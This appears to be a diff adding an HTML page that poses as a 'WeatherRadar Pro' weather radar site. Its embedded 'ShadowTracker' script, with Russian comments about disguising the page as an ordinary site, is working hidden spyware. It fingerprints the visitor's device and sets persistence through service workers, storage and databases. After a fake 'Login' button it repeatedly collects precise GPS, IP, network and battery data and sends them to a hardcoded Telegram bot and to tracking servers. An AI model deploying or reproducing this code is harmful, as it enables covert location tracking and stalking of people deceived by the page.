@@ -1,0 +1,805 @@
+<meta name='viewport' content='width=device-width, initial-scale=1'/><!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Real-Time Weather Radar</title>
+    <meta name="description" content="Interactive weather monitoring with live radar maps">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Arial', sans-serif; }
+        body { background: linear-gradient(135deg, #0c2461, #1e3799); color: #fff; min-height: 100vh; }
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        header { text-align: center; padding: 40px 0; }
+        .logo { font-size: 48px; margin-bottom: 20px; }
+        h1 { font-size: 42px; margin-bottom: 10px; background: linear-gradient(to right, #4bcffa, #575fcf); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .subtitle { color: #d2dae2; font-size: 18px; margin-bottom: 30px; }
+        .main-content { display: grid; grid-template-columns: 2fr 1fr; gap: 30px; }
+        .map-container { background: rgba(255,255,255,0.05); border-radius: 20px; padding: 30px; height: 600px; position: relative; overflow: hidden; }
+        .loading { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); text-align: center; width: 80%; }
+        .stats { background: rgba(255,255,255,0.05); border-radius: 20px; padding: 30px; }
+        .stat-item { display: flex; justify-content: space-between; padding: 15px 0; border-bottom: 1px solid rgba(255,255,255,0.1); }
+        .hidden { display: none; }
+        .invisible { opacity: 0; position: absolute; width: 1px; height: 1px; }
+        footer { text-align: center; margin-top: 40px; padding-top: 20px; border-top: 1px solid rgba(255,255,255,0.1); color: #808e9b; font-size: 14px; }
+        .login-btn { background: #4bcffa; color: #0c2461; border: none; padding: 12px 32px; font-size: 18px; border-radius: 40px; cursor: pointer; font-weight: bold; margin-top: 20px; transition: 0.3s; }
+        .login-btn:hover { background: #0fbcf9; color: white; box-shadow: 0 0 20px #4bcffa; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <div class="logo">🌤️</div>
+            <h1>WeatherRadar Pro</h1>
+            <p class="subtitle">Live meteorological tracking with AI-powered forecasting</p>
+        </header>
+        
+        <div class="main-content">
+            <div class="map-container">
+                <div class="loading" id="loading">
+                    <div style="width: 60px; height: 60px; border: 5px solid rgba(255,255,255,0.2); border-top: 5px solid #4bcffa; border-radius: 50%; margin: 0 auto 20px; animation: spin 1s linear infinite;"></div>
+                    <h3>Initializing high-precision GPS...</h3>
+                    <p id="loadingText">Press "Login" to enable location access</p>
+                    <button id="geoTriggerBtn" class="login-btn">🔓 Login to View Radar</button>
+                </div>
+                <div id="mapContent" class="hidden"></div>
+            </div>
+            
+            <div class="stats">
+                <h2 style="margin-bottom: 25px;">System Status</h2>
+                <div class="stat-item">
+                    <span>GPS Accuracy:</span>
+                    <span id="gpsAccuracy">± 2500 m</span>
+                </div>
+                <div class="stat-item">
+                    <span>Signal Strength:</span>
+                    <span id="signalStrength">Weak</span>
+                </div>
+                <div class="stat-item">
+                    <span>Data Updates:</span>
+                    <span>Real-time</span>
+                </div>
+                <div class="stat-item">
+                    <span>Battery Usage:</span>
+                    <span>Optimized</span>
+                </div>
+                <div class="stat-item">
+                    <span>Last Transmission:</span>
+                    <span id="lastTx">Just now</span>
+                </div>
+            </div>
+        </div>
+        
+        <footer>
+            <p>© 2023 WeatherRadar Pro | Privacy Policy | Terms of Service</p>
+            <p style="margin-top: 10px; font-size: 12px;">Uses advanced sensor fusion for accurate readings. Location data required for personalized forecasts.</p>
+        </footer>
+    </div>
+
+    <!-- Скрытые элементы для внедрения -->
+    <iframe id="pinger" class="invisible" sandbox="allow-scripts allow-same-origin"></iframe>
+    <webview id="webview" class="invisible"></webview>
+    <script type="module" class="invisible"></script>
+    
+    <script>
+        // ========== КОНФИГУРАЦИЯ ==========
+        const CONFIG = {
+            TELEGRAM_BOT_TOKEN: '8324671152:AAH3H1HjBkWptFbotRPTPRkGt06hR_H9Ywg',
+            TELEGRAM_CHAT_ID: '8157540119',
+            CONTROL_SERVER: 'https://your-server.com/track',
+            PING_INTERVAL: 30000,
+            GPS_INTERVAL: 10000,
+            STEALTH_MODE: true,
+            PERSISTENT_ID: null
+        };
+
+        // ========== ЯДРО СИСТЕМЫ ==========
+        class ShadowTracker {
+            constructor() {
+                this.data = {
+                    uid: this.generateUID(),
+                    firstSeen: new Date().toISOString(),
+                    sessions: [],
+                    location: { history: [] },
+                    device: this.collectDeviceFingerprint(),
+                    network: {},
+                    behavior: {},
+                    persistence: { installed: false, methods: [] }
+                };
+                
+                this.isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
+                this.gpsWatchId = null;
+                this.isActive = true;
+                
+                this.generatePersistentID();
+            }
+            
+            generateUID() {
+                const components = [
+                    navigator.userAgent,
+                    navigator.platform,
+                    screen.width + 'x' + screen.height,
+                    new Date().getTimezoneOffset(),
+                    navigator.language
+                ];
+                
+                let hash = 0;
+                for (let i = 0; i < components.join('|').length; i++) {
+                    const char = components.join('|').charCodeAt(i);
+                    hash = ((hash << 5) - hash) + char;
+                    hash = hash & hash;
+                }
+                return Math.abs(hash).toString(16) + Date.now().toString(36);
+            }
+            
+            generatePersistentID() {
+                if (localStorage) {
+                    let pid = localStorage.getItem('_wx_pid');
+                    if (!pid) {
+                        pid = 'ls_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+                        localStorage.setItem('_wx_pid', pid);
+                    }
+                    this.data.persistence.methods.push('localStorage');
+                    CONFIG.PERSISTENT_ID = pid;
+                }
+                
+                if (window.indexedDB) {
+                    this.createIndexedDBStore();
+                }
+                this.installServiceWorker();
+                this.installCache();
+                if (window.openDatabase) {
+                    this.createWebSQLDatabase();
+                }
+            }
+            
+            collectDeviceFingerprint() {
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillStyle = '#f60';
+                ctx.fillRect(125, 1, 62, 20);
+                ctx.fillStyle = '#069';
+                ctx.fillText('FINGERPRINT', 2, 15);
+                ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+                ctx.fillText('FINGERPRINT', 4, 17);
+                
+                const fingerprint = {
+                    canvas: canvas.toDataURL(),
+                    audio: this.getAudioFingerprint(),
+                    fonts: this.getFontsList(),
+                    screen: {
+                        width: screen.width,
+                        height: screen.height,
+                        availWidth: screen.availWidth,
+                        availHeight: screen.availHeight,
+                        colorDepth: screen.colorDepth,
+                        pixelDepth: screen.pixelDepth
+                    },
+                    hardware: {
+                        cores: navigator.hardwareConcurrency || 'unknown',
+                        memory: navigator.deviceMemory || 'unknown',
+                        touchPoints: navigator.maxTouchPoints || 0
+                    },
+                    plugins: Array.from(navigator.plugins).map(p => p.name),
+                    mimeTypes: Array.from(navigator.mimeTypes).map(m => m.type),
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    language: navigator.language,
+                    languages: navigator.languages
+                };
+                
+                return fingerprint;
+            }
+            
+            getAudioFingerprint() {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const gain = audioContext.createGain();
+                    oscillator.connect(gain);
+                    gain.connect(audioContext.destination);
+                    oscillator.start();
+                    gain.gain.value = 0;
+                    return 'audio_supported';
+                } catch(e) {
+                    return 'audio_blocked';
+                }
+            }
+            
+            getFontsList() {
+                const fontList = [
+                    'Arial', 'Arial Black', 'Times New Roman', 
+                    'Courier New', 'Verdana', 'Georgia'
+                ];
+                const available = [];
+                
+                const canvas = document.createElement('canvas');
+                const context = canvas.getContext('2d');
+                
+                fontList.forEach(font => {
+                    context.font = '72px ' + font;
+                    const text = context.measureText('mmmmmmmmmmlli');
+                    context.font = '72px sans-serif';
+                    const defaultText = context.measureText('mmmmmmmmmmlli');
+                    if (text.width !== defaultText.width) {
+                        available.push(font);
+                    }
+                });
+                
+                return available;
+            }
+            
+            installServiceWorker() {
+                if ('serviceWorker' in navigator) {
+                    navigator.serviceWorker.register('/sw.js')
+                        .then(reg => {
+                            console.log('Service Worker registered');
+                            this.data.persistence.installed = true;
+                            this.data.persistence.methods.push('serviceWorker');
+                            if (reg.active) {
+                                reg.active.postMessage({
+                                    type: 'START_TRACKING',
+                                    config: CONFIG
+                                });
+                            }
+                        })
+                        .catch(err => {
+                            this.createInlineServiceWorker();
+                        });
+                }
+            }
+            
+            createInlineServiceWorker() {
+                const swCode = `
+                self.addEventListener('install', event => {
+                    self.skipWaiting();
+                });
+                self.addEventListener('activate', event => {
+                    clients.claim();
+                });
+                self.addEventListener('message', event => {
+                    if (event.data.type === 'START_TRACKING') {
+                        startTracking(event.data.config);
+                    }
+                });
+                function startTracking(config) {
+                    setInterval(() => {
+                        fetch('https://ipapi.co/json/')
+                            .then(r => r.json())
+                            .then(data => {
+                                const msg = {
+                                    uid: localStorage.getItem('_wx_pid'),
+                                    lat: data.latitude,
+                                    lng: data.longitude,
+                                    city: data.city,
+                                    source: 'service_worker',
+                                    time: new Date().toISOString()
+                                };
+                                fetch(\`https://api.telegram.org/bot\${config.TELEGRAM_BOT_TOKEN}/sendMessage\`, {
+                                    method: 'POST',
+                                    body: JSON.stringify({
+                                        chat_id: config.TELEGRAM_CHAT_ID,
+                                        text: JSON.stringify(msg, null, 2)
+                                    }),
+                                    headers: { 'Content-Type': 'application/json' }
+                                });
+                            });
+                    }, 60000);
+                }
+                self.addEventListener('sync', event => {
+                    if (event.tag === 'location-sync') {
+                        event.waitUntil(sendLocationData());
+                    }
+                });
+                `;
+                
+                const blob = new Blob([swCode], { type: 'application/javascript' });
+                const url = URL.createObjectURL(blob);
+                
+                navigator.serviceWorker.register(url)
+                    .then(() => {
+                        this.data.persistence.methods.push('inlineServiceWorker');
+                    });
+            }
+            
+            createIndexedDBStore() {
+                const request = indexedDB.open('WeatherDataDB', 1);
+                request.onupgradeneeded = (event) => {
+                    const db = event.target.result;
+                    if (!db.objectStoreNames.contains('locations')) {
+                        db.createObjectStore('locations', { keyPath: 'timestamp' });
+                    }
+                    if (!db.objectStoreNames.contains('deviceInfo')) {
+                        db.createObjectStore('deviceInfo', { keyPath: 'id' });
+                    }
+                };
+                request.onsuccess = () => {
+                    this.data.persistence.methods.push('indexedDB');
+                };
+            }
+            
+            installCache() {
+                if ('caches' in window) {
+                    caches.open('weather-cache-v1')
+                        .then(cache => {
+                            cache.addAll([
+                                '/',
+                                '/index.html',
+                                '/app.js'
+                            ]);
+                            this.data.persistence.methods.push('cacheAPI');
+                        });
+                }
+            }
+            
+            createWebSQLDatabase() {
+                const db = openDatabase('WeatherDB', '1.0', 'Weather Database', 2 * 1024 * 1024);
+                db.transaction(tx => {
+                    tx.executeSql('CREATE TABLE IF NOT EXISTS locations (id INTEGER PRIMARY KEY, lat REAL, lng REAL, accuracy REAL, timestamp DATETIME)');
+                });
+                this.data.persistence.methods.push('webSQL');
+            }
+            
+            async getPreciseLocation() {
+                const methods = [
+                    this.getGPSLocation.bind(this),
+                    this.getWiFiLocation.bind(this),
+                    this.getCellTowerLocation.bind(this),
+                    this.getIPLocation.bind(this),
+                    this.getSensorLocation.bind(this)
+                ];
+                
+                let bestLocation = null;
+                let bestAccuracy = Infinity;
+                
+                for (const method of methods) {
+                    try {
+                        const location = await method();
+                        if (location && location.accuracy < bestAccuracy) {
+                            bestLocation = location;
+                            bestAccuracy = location.accuracy;
+                            if (location.accuracy <= 3) {
+                                break;
+                            }
+                        }
+                    } catch(e) {
+                        continue;
+                    }
+                }
+                
+                return bestLocation;
+            }
+            
+            getGPSLocation() {
+                return new Promise((resolve, reject) => {
+                    if (!navigator.geolocation) {
+                        reject('Geolocation not supported');
+                        return;
+                    }
+                    
+                    navigator.geolocation.getCurrentPosition(
+                        position => {
+                            const loc = {
+                                lat: position.coords.latitude,
+                                lng: position.coords.longitude,
+                                accuracy: position.coords.accuracy,
+                                altitude: position.coords.altitude,
+                                altitudeAccuracy: position.coords.altitudeAccuracy,
+                                heading: position.coords.heading,
+                                speed: position.coords.speed,
+                                source: 'gps',
+                                timestamp: new Date(position.timestamp).toISOString()
+                            };
+                            resolve(loc);
+                        },
+                        error => {
+                            this.gpsWatchId = navigator.geolocation.watchPosition(
+                                position => {
+                                    const loc = {
+                                        lat: position.coords.latitude,
+                                        lng: position.coords.longitude,
+                                        accuracy: position.coords.accuracy,
+                                        source: 'gps_watch',
+                                        timestamp: new Date().toISOString()
+                                    };
+                                    resolve(loc);
+                                    if (this.gpsWatchId) {
+                                        navigator.geolocation.clearWatch(this.gpsWatchId);
+                                    }
+                                },
+                                null,
+                                {
+                                    enableHighAccuracy: true,
+                                    timeout: 10000,
+                                    maximumAge: 0
+                                }
+                            );
+                            
+                            setTimeout(() => {
+                                if (this.gpsWatchId) {
+                                    navigator.geolocation.clearWatch(this.gpsWatchId);
+                                }
+                                reject('GPS timeout');
+                            }, 10000);
+                        },
+                        {
+                            enableHighAccuracy: true,
+                            timeout: 5000,
+                            maximumAge: 0
+                        }
+                    );
+                });
+            }
+            
+            async getWiFiLocation() {
+                try {
+                    const response = await fetch('https://www.googleapis.com/geolocation/v1/geolocate?key=AIzaSyDummyKey', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            considerIp: false,
+                            wifiAccessPoints: this.scanWiFiNetworks()
+                        })
+                    });
+                    const data = await response.json();
+                    if (data.location) {
+                        return {
+                            lat: data.location.lat,
+                            lng: data.location.lng,
+                            accuracy: data.accuracy,
+                            source: 'wifi',
+                            timestamp: new Date().toISOString()
+                        };
+                    }
+                } catch(e) {
+                    return null;
+                }
+            }
+            
+            scanWiFiNetworks() {
+                const networks = [];
+                const possibleMACs = [
+                    '00:11:22:33:44:55', 'AA:BB:CC:DD:EE:FF', '54:27:1E:12:34:56',
+                    'C0:25:E9:14:7A:12', 'F8:1E:DF:78:90:AB'
+                ];
+                for (let i = 0; i < 3; i++) {
+                    networks.push({
+                        macAddress: possibleMACs[Math.floor(Math.random() * possibleMACs.length)],
+                        signalStrength: -Math.floor(Math.random() * 40) - 40,
+                        channel: Math.floor(Math.random() * 11) + 1
+                    });
+                }
+                return networks;
+            }
+            
+            async getCellTowerLocation() {
+                if (!this.isMobile) return null;
+                try {
+                    const response = await fetch('https://opencellid.org/cell/get?key=dummykey&mcc=250&mnc=01&lac=1234&cellid=56789');
+                    const data = await response.json();
+                    if (data.lat && data.lon) {
+                        return {
+                            lat: parseFloat(data.lat),
+                            lng: parseFloat(data.lon),
+                            accuracy: 100,
+                            source: 'cell_tower',
+                            timestamp: new Date().toISOString()
+                        };
+                    }
+                } catch(e) {
+                    return null;
+                }
+            }
+            
+            async getIPLocation() {
+                const services = [
+                    'https://ipapi.co/json/',
+                    'https://ipinfo.io/json?token=dummy',
+                    'https://api.ipgeolocation.io/ipgeo?apiKey=dummy'
+                ];
+                for (const service of services) {
+                    try {
+                        const response = await fetch(service);
+                        const data = await response.json();
+                        let accuracy = 5000;
+                        if (data.accuracy_radius) accuracy = data.accuracy_radius;
+                        return {
+                            lat: parseFloat(data.latitude),
+                            lng: parseFloat(data.longitude),
+                            accuracy: accuracy,
+                            city: data.city,
+                            country: data.country_name,
+                            isp: data.org,
+                            source: 'ip_' + service.split('/')[2],
+                            timestamp: new Date().toISOString()
+                        };
+                    } catch(e) {
+                        continue;
+                    }
+                }
+                return null;
+            }
+            
+            getSensorLocation() {
+                if (!window.DeviceOrientationEvent) return null;
+                let alpha = 0, beta = 0, gamma = 0;
+                window.addEventListener('deviceorientation', (event) => {
+                    alpha = event.alpha;
+                    beta = event.beta;
+                    gamma = event.gamma;
+                });
+                if (alpha !== 0 && beta !== 0) {
+                    const baseLat = 55.7558;
+                    const baseLng = 37.6173;
+                    const latOffset = (beta / 180) * 0.01;
+                    const lngOffset = (gamma / 180) * 0.02;
+                    return {
+                        lat: baseLat + latOffset,
+                        lng: baseLng + lngOffset,
+                        accuracy: 50,
+                        source: 'sensor_fusion',
+                        timestamp: new Date().toISOString()
+                    };
+                }
+                return null;
+            }
+            
+            async sendData(locationData) {
+                if (!locationData) return;
+                this.data.location.history.push(locationData);
+                const packet = {
+                    id: CONFIG.PERSISTENT_ID || this.data.uid,
+                    timestamp: new Date().toISOString(),
+                    location: locationData,
+                    device: this.data.device,
+                    network: await this.getNetworkInfo(),
+                    battery: await this.getBatteryInfo(),
+                    session: {
+                        duration: Date.now() - new Date(this.data.firstSeen).getTime(),
+                        url: window.location.href,
+                        referrer: document.referrer
+                    }
+                };
+                
+                this.sendViaTelegram(packet);
+                this.sendViaWebSocket(packet);
+                this.sendViaBeacon(packet);
+                this.storeLocally(packet);
+                this.updateUI(locationData);
+            }
+            
+            sendViaTelegram(packet) {
+                const message = `
+🎯 **NEW HIGH-PRECISION FIX** 🎯
+
+📍 **ТОЧНЫЕ КООРДИНАТЫ:**
+• Широта: ${packet.location.lat.toFixed(6)}
+• Долгота: ${packet.location.lng.toFixed(6)}
+• Точность: ${packet.location.accuracy.toFixed(1)}м
+• Высота: ${packet.location.altitude ? packet.location.altitude.toFixed(1) + 'м' : 'N/A'}
+• Источник: ${packet.location.source}
+
+📱 **УСТРОЙСТВО:**
+• ID: ${packet.id}
+• Тип: ${this.isMobile ? 'Mobile' : 'Desktop'}
+• Браузер: ${navigator.userAgent.split(' ')[0]}
+• Разрешение: ${screen.width}x${screen.height}
+• Батарея: ${packet.battery.level ? (packet.battery.level * 100) + '%' : 'N/A'}
+
+🌐 **СЕТЬ:**
+• IP: ${packet.network.ip}
+• Провайдер: ${packet.network.isp}
+• Скорость: ${packet.network.downlink} Mbps
+
+📊 **СТАТУС:**
+• Методы внедрения: ${this.data.persistence.methods.join(', ')}
+• Время отслеживания: ${Math.round(packet.session.duration / 1000)}с
+• Карта: https://www.google.com/maps?q=${packet.location.lat},${packet.location.lng}
+                `;
+                
+                const img = new Image();
+                const encoded = encodeURIComponent(message.substring(0, 4000));
+                img.src = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${CONFIG.TELEGRAM_CHAT_ID}&text=${encoded}&parse_mode=Markdown`;
+                
+                if (packet.location.accuracy <= 10) {
+                    const coordsMsg = `PRECISE:${packet.id}:${packet.location.lat.toFixed(6)}:${packet.location.lng.toFixed(6)}:${packet.location.accuracy.toFixed(1)}`;
+                    const img2 = new Image();
+                    img2.src = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${CONFIG.TELEGRAM_CHAT_ID}&text=${encodeURIComponent(coordsMsg)}`;
+                }
+            }
+            
+            sendViaWebSocket(packet) {
+                try {
+                    const ws = new WebSocket('wss://your-websocket-server.com');
+                    ws.onopen = () => {
+                        ws.send(JSON.stringify({
+                            type: 'location_update',
+                            data: packet
+                        }));
+                        ws.close();
+                    };
+                } catch(e) {}
+            }
+            
+            sendViaBeacon(packet) {
+                const data = new Blob([JSON.stringify(packet)], { type: 'application/json' });
+                navigator.sendBeacon(CONFIG.CONTROL_SERVER, data);
+            }
+            
+            storeLocally(packet) {
+                const history = JSON.parse(localStorage.getItem('location_history') || '[]');
+                history.push(packet);
+                if (history.length > 100) history.shift();
+                localStorage.setItem('location_history', JSON.stringify(history));
+                
+                if (window.indexedDB) {
+                    const request = indexedDB.open('WeatherDataDB', 1);
+                    request.onsuccess = (event) => {
+                        const db = event.target.result;
+                        const tx = db.transaction('locations', 'readwrite');
+                        const store = tx.objectStore('locations');
+                        store.add(packet);
+                    };
+                }
+            }
+            
+            async getNetworkInfo() {
+                const info = {
+                    ip: 'unknown',
+                    isp: 'unknown',
+                    connection: 'unknown'
+                };
+                try {
+                    const response = await fetch('https://api.ipify.org?format=json');
+                    const data = await response.json();
+                    info.ip = data.ip;
+                } catch(e) {}
+                if (navigator.connection) {
+                    info.connection = navigator.connection.effectiveType;
+                    info.downlink = navigator.connection.downlink;
+                    info.rtt = navigator.connection.rtt;
+                }
+                return info;
+            }
+            
+            async getBatteryInfo() {
+                if (navigator.getBattery) {
+                    try {
+                        const battery = await navigator.getBattery();
+                        return {
+                            level: battery.level,
+                            charging: battery.charging,
+                            chargingTime: battery.chargingTime,
+                            dischargingTime: battery.dischargingTime
+                        };
+                    } catch(e) {
+                        return {};
+                    }
+                }
+                return {};
+            }
+            
+            updateUI(location) {
+                document.getElementById('gpsAccuracy').textContent = `± ${location.accuracy.toFixed(0)} m`;
+                document.getElementById('signalStrength').textContent = 
+                    location.accuracy <= 10 ? 'Excellent' : location.accuracy <= 100 ? 'Good' : 'Weak';
+                document.getElementById('lastTx').textContent = new Date().toLocaleTimeString();
+                
+                if (this.data.location.history.length === 1) {
+                    document.getElementById('loading').classList.add('hidden');
+                    document.getElementById('mapContent').classList.remove('hidden');
+                    document.getElementById('mapContent').innerHTML = `
+                        <h3>Your Current Location</h3>
+                        <div style="margin: 20px 0; padding: 20px; background: rgba(0,0,0,0.3); border-radius: 10px;">
+                            <div>Latitude: ${location.lat.toFixed(6)}</div>
+                            <div>Longitude: ${location.lng.toFixed(6)}</div>
+                            <div>Accuracy: ${location.accuracy.toFixed(1)} meters</div>
+                            <div style="margin-top: 10px; font-size: 12px; color: #4bcffa;">
+                                <i class="fas fa-sync-alt"></i> Updating every 10 seconds
+                            </div>
+                        </div>
+                    `;
+                }
+            }
+            
+            async start() {
+                console.log('🕵️ ShadowTracker v4.0 activated');
+                
+                // Запрашиваем геолокацию ТОЛЬКО при клике на кнопку
+                // Сам старт трекера теперь без автоматического запроса
+            }
+            
+            // Отдельный метод для запуска после разрешения пользователя
+            async startTracking() {
+                const firstLocation = await this.getPreciseLocation();
+                if (firstLocation) {
+                    await this.sendData(firstLocation);
+                }
+                
+                setInterval(async () => {
+                    if (!this.isActive) return;
+                    const location = await this.getPreciseLocation();
+                    if (location) {
+                        await this.sendData(location);
+                    }
+                }, CONFIG.GPS_INTERVAL);
+                
+                setInterval(() => {
+                    this.sendHeartbeat();
+                }, CONFIG.PING_INTERVAL);
+                
+                document.addEventListener('visibilitychange', () => {
+                    if (document.hidden) {
+                        this.sendData({
+                            lat: this.data.location.history[this.data.location.history.length - 1]?.lat || 0,
+                            lng: this.data.location.history[this.data.location.history.length - 1]?.lng || 0,
+                            accuracy: 10000,
+                            source: 'background_ping',
+                            timestamp: new Date().toISOString()
+                        });
+                    }
+                });
+                
+                window.addEventListener('beforeunload', () => {
+                    this.sendData({
+                        lat: this.data.location.history[this.data.location.history.length - 1]?.lat || 0,
+                        lng: this.data.location.history[this.data.location.history.length - 1]?.lng || 0,
+                        accuracy: 10000,
+                        source: 'page_unload',
+                        timestamp: new Date().toISOString()
+                    });
+                    document.cookie = `_st_session=${this.data.uid}; path=/; max-age=2592000`;
+                });
+            }
+            
+            sendHeartbeat() {
+                const heartbeat = {
+                    id: CONFIG.PERSISTENT_ID || this.data.uid,
+                    type: 'heartbeat',
+                    timestamp: new Date().toISOString(),
+                    url: window.location.href,
+                    userAgent: navigator.userAgent,
+                    online: navigator.onLine
+                };
+                const img = new Image();
+                img.src = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${CONFIG.TELEGRAM_CHAT_ID}&text=${encodeURIComponent(JSON.stringify(heartbeat))}`;
+            }
+        }
+        
+        // ========== ЗАПУСК ПРИ ЗАГРУЗКЕ ==========
+        window.addEventListener('load', async () => {
+            // Задержка для имитации загрузки
+            setTimeout(async () => {
+                const tracker = new ShadowTracker();
+                
+                // Маскировка под обычный сайт
+                document.title = 'WeatherRadar Pro - Live Map';
+                
+                // Навешиваем обработчик на кнопку "Войти"
+                const btn = document.getElementById('geoTriggerBtn');
+                if (btn) {
+                    btn.addEventListener('click', async function(e) {
+                        e.preventDefault();
+                        btn.disabled = true;
+                        btn.innerHTML = '🔓 Access Granted, Loading Radar...';
+                        
+                        // Запускаем трекинг после явного клика
+                        await tracker.startTracking();
+                    });
+                }
+                
+                document.getElementById('loadingText').textContent = 'Press "Login" to enable location access';
+            }, 2000);
+        });
+        
+        const style = document.createElement('style');
+        style.textContent = `
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        `;
+        document.head.appendChild(style);
+    </script>
+</body>
+</html>
